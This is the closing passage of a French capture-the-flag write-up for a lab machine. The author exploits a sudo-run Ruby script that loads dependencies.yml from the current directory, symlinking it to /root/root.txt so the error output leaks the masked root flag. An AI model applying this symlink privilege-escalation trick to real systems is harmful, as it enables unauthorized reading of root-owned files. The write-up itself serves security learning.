+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">list_from_file</span>
+</span></span><span class="line"><span class="cl">    <span class="no">YAML</span><span class="o">.</span><span class="n">load</span><span class="p">(</span><span class="no">File</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="s2">&#34;dependencies.yml&#34;</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl"><span class="k">end</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">list_local_gems</span>
+</span></span><span class="line"><span class="cl">    <span class="no">Gem</span><span class="o">::</span><span class="no">Specification</span><span class="o">.</span><span class="n">sort_by</span><span class="p">{</span> <span class="o">|</span><span class="n">g</span><span class="o">|</span> <span class="o">[</span><span class="n">g</span><span class="o">.</span><span class="n">name</span><span class="o">.</span><span class="n">downcase</span><span class="p">,</span> <span class="n">g</span><span class="o">.</span><span class="n">version</span><span class="o">]</span> <span class="p">}</span><span class="o">.</span><span class="n">map</span><span class="p">{</span><span class="o">|</span><span class="n">g</span><span class="o">|</span> <span class="o">[</span><span class="n">g</span><span class="o">.</span><span class="n">name</span><span class="p">,</span> <span class="n">g</span><span class="o">.</span><span class="n">version</span><span class="o">.</span><span class="n">to_s</span><span class="o">]</span><span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="k">end</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">gems_file</span> <span class="o">=</span> <span class="n">list_from_file</span>
+</span></span><span class="line"><span class="cl"><span class="n">gems_local</span> <span class="o">=</span> <span class="n">list_local_gems</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">gems_file</span><span class="o">.</span><span class="n">each</span> <span class="k">do</span> <span class="o">|</span><span class="n">file_name</span><span class="p">,</span> <span class="n">file_version</span><span class="o">|</span>
+</span></span><span class="line"><span class="cl">    <span class="n">gems_local</span><span class="o">.</span><span class="n">each</span> <span class="k">do</span> <span class="o">|</span><span class="n">local_name</span><span class="p">,</span> <span class="n">local_version</span><span class="o">|</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span><span class="p">(</span><span class="n">file_name</span> <span class="o">==</span> <span class="n">local_name</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">if</span><span class="p">(</span><span class="n">file_version</span> <span class="o">!=</span> <span class="n">local_version</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="nb">puts</span> <span class="s2">&#34;Installed version differs from the one specified in file: &#34;</span> <span class="o">+</span> <span class="n">local_name</span>
+</span></span><span class="line"><span class="cl">            <span class="k">else</span>
+</span></span><span class="line"><span class="cl">                <span class="nb">puts</span> <span class="s2">&#34;Installed version is equals to the one specified in file: &#34;</span> <span class="o">+</span> <span class="n">local_name</span>
+</span></span><span class="line"><span class="cl">            <span class="k">end</span>
+</span></span><span class="line"><span class="cl">        <span class="k">end</span>
+</span></span><span class="line"><span class="cl">    <span class="k">end</span>
+</span></span><span class="line"><span class="cl"><span class="k">end</span></span></span></code></pre></div>
+<figcaption>Fichier /opt/update_dependencies.rb</figcaption>
+</figure><p>Il permet d&rsquo;aller lire le fichier <code>dependencies.yml</code> (en tant que root du coup), le truc c&rsquo;est qu&rsquo;il n&rsquo;y a pas de chemin de précisé pour le fichier. Il suffit de lancer le programme depuis un endroit où on peut écrire un fichier <code>dependencies.yml</code>, lancer le programme et il devrait lire (en tant que root&hellip;).</p>
+<p>Finalement je créé plutôt un lien symbolique vers le <code>root.txt</code> (qui est toujours dans le /root &hellip;)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[henry@precious:/opt/sample]</span>$ cd <span class="nv">$HOME</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[henry@precious:~]</span>$ mkdir .x6r3g <span class="o">&amp;&amp;</span> <span class="nf">cd</span> .x6r3g/
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[henry@precious:~/.x6r3g]</span>$ ln <span class="l">-s</span> /root/root.txt dependencies.yml
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[henry@precious:~/.x6r3g]</span>$ sudo /usr/bin/ruby /opt/update_dependencies.rb
+</span></span><span class="line"><span class="cl"><span class="nf">Traceback</span> <span class="o">(</span><span class="nf">most</span> recent call last<span class="o">)</span>:
+</span></span><span class="line"><span class="cl"><span class="nf">/opt/update_dependencies.rb:20:in</span> <span class="o">`</span><span class="nv">&lt;main&gt;</span><span class="s1">&#39;: undefined method `each&#39;</span> \
+</span></span><span class="line"><span class="cl"> for <span class="s2">&#34;91dba6ca****************&#34;</span>:String <span class="o">(</span><span class="nf">NoMethodError</span><span class="o">)</span>
+</span></span></code></pre></div><p>It works !</p>
+</section>
+
+
+  </article>
+</main>
+<footer>
+  <div>
+    <div>
+      <br><span class="theme-info">
+        Propulsé par <a href="https://gohugo.io/">Hugo</a> avec <a href="https://github.com/6r3g/hugo-theme-rfcish">RFCish</a>
+      </span><span class="copyright">6r3g © 2026 </span></div>
+  </div>
+</footer>
+</body>
+</html>
